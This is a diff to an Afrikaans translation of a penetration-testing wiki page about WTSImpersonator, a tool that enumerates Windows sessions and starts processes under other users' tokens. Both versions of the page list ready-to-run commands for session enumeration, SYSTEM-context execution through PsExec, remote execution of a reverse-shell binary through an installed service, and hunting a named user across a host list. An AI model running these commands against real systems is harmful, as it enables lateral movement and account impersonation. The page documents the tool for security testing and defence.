@@ -1,55 +1,57 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>WTS-nabootser
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**, deur Omri Baso, gebruik Windows Terminal Services APIs wat deur die `\\pipe\LSM_API_service` RPC named pipe blootgestel word om aangemelde sessies te enumerateer en 'n proses met 'n geselekteerde gebruiker se token te begin. Dit ondersteun plaaslike enumeration en uitvoering, sowel as remote service-based workflows.<sup>[[1]](#references)</sup>
+**WTSImpersonator**, deur Omri Baso, gebruik Windows Terminal Services-API's wat via die `\\pipe\LSM_API_service` RPC-benoemde pyp beskikbaar gestel word om aangemelde sessies op te som en 'n proses met 'n geselekteerde gebruiker se token te begin. Dit ondersteun plaaslike opsomming en uitvoering, asook afgeleë diensgebaseerde werkvloeie.<sup>[[1]](#references)</sup>
 
-## Kernfunksionaliteit
+## <span class="translation-source-anchor" id="core-functionality"></span>Kernfunksionaliteit
 
-Die plaaslike execution flow gebruik die volgende API sequence:<sup>[[1]](#references)[[2]](#references)</sup>
+Die plaaslike uitvoeringsvloei gebruik die volgende API-volgorde:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Modules en gebruik
 
-- **Enumereer gebruikers:** Die tool kan sessies op die plaaslike of 'n remote host enumereer.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Modules en gebruik
 
-- Plaaslik:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- Remote, spesifiseer 'n IP-adres of hostname:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Som gebruikers op:** Die nutsding kan sessies op die plaaslike of 'n afgeleë gasheer opsom.
 
-- **Voer commands uit:** Die `exec`- en `exec-remote`-modules benodig 'n service-konteks. Microsoft dokumenteer dat `WTSQueryUserToken` vereis dat die caller as `LocalSystem` met die `SE_TCB_NAME` privilege loop.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - Spesifiseer 'n IP-adres of gasheernaam vir gebruik op afstand:
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Plaaslike command execution:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec kan 'n `LocalSystem` command prompt vir testing begin:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Voer opdragte uit:** Die `exec`- en `exec-remote`-modules benodig 'n dienskonteks. Microsoft dokumenteer dat `WTSQueryUserToken` vereis dat die oproeper as `LocalSystem` met die `SE_TCB_NAME`-voorreg loop.<sup>[[2]](#references)</sup>
 
-- **Remote command execution:** Die remote mode skep 'n service op die target in 'n PsExec-agtige workflow en vereis dus regte om daardie service te installeer en te begin.<sup>[[1]](#references)</sup>
+  - Plaaslike opdraguitvoering:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - PsExec kan 'n `LocalSystem`-opdragprompt begin om te toets:
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Voorbeeld:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Afgeleë opdraguitvoering:** Die afgeleë modus skep 'n diens op die teiken in 'n PsExec-agtige werkvloei en vereis dus regte om daardie diens te installeer en te begin.<sup>[[1]](#references)</sup>
 
-- **User hunting:** Die `user-hunter`-module soek deur 'n host-lys vir 'n genoemde gebruiker se sessie en probeer om die verskafde program in daardie konteks uit te voer.<sup>[[1]](#references)</sup>
-- Gebruikvoorbeeld:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Soek na gebruikers:** Die `user-hunter`-module deursoek 'n gasheerlys vir 'n genoemde gebruiker se sessie en probeer om die verskafde program in daardie konteks uit te voer.<sup>[[1]](#references)</sup>
+  - Gebruiksvoorbeeld:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
 - [1] [OmriBaso/WTSImpersonator](https://github.com/OmriBaso/WTSImpersonator)
-- [2] [Microsoft: `WTSQueryUserToken` funksie](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
+- [2] [Microsoft: `WTSQueryUserToken`-funksie](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
 
 {{#include ../../banners/hacktricks-training.md}}
